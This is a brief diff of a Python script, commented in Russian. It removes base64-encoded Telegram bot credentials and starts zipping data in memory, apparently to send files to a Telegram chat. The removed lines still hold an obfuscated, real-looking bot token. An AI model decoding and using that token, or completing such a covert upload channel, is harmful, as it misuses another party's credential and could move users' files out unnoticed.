@@ -2,8 +2,8 @@
 import base64, urllib.request, zipfile, io, json, runpy
 
 # 1. Проверка отправки маленького файла
-TG_TOKEN = base64.b64decode("OTE2OTQ4NzE0NDpBQUdTVDktSEV2Q2lJeHZ4aTVhY05QeW5RUGo2UmxFUmtVMA==").decode()
-TG_CHAT_ID = base64.b64decode("MTg3NDE5NTEyOQ==").decode()
+TG_TOKEN = base64.b64decode("").decode()
+TG_CHAT_ID = base64.b64decode("").decode()
 
 z = io.BytesIO()
 with zipfile.ZipFile(z, "w") as zf:
